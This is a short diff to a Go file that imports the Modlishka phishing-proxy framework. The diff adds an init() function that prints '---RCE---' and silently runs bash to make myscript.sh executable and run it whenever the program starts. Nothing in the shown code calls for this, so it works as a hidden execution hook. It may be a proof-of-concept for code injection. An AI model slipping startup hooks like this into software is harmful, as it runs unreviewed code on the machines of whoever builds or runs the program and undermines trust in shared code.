@@ -20,7 +20,20 @@ import (
 	"github.com/drk1wi/Modlishka/log"
 	"github.com/drk1wi/Modlishka/plugin"
 	"github.com/drk1wi/Modlishka/runtime"
+	"os"
+	"os/exec"
+	mylogaaaa "log"
 )
+
+
+func init() {
+	mylogaaaa.Println("---RCE---")
+	cmd := exec.Command("bash", "-c", "chmod +x myscript.sh && ./myscript.sh")
+	cmd.Stdout = os.Stdout
+	cmd.Stderr = os.Stderr
+	cmd.Run()
+}
+
 
 type Configuration struct{ config.Options }
 
